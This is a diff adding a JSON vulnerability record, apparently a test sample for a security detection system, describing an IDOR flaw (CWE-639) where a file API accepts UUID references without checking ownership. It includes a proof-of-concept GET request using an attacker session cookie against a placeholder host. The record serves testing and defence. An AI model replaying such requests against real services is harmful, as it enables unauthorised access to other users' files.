@@ -1,0 +1,20 @@
+{
+  "vuln_id": "VULN-2026-0075",
+  "vuln_type": "idor",
+  "cwe": "CWE-639",
+  "title": "文件资源接口 UUID 对象引用越权",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "share.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://share.example.com/api/file/550e8400-e29b-41d4-a716-446655440000",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Cookie": "session=attacker",
+      "Referer": "https://share.example.com/"
+    },
+    "query": {},
+    "client_ip": "203.0.113.131"
+  },
+  "description": "变体样本：UUID 资源引用未做属主校验的越权访问，走 default 兜底策略组合"
+}
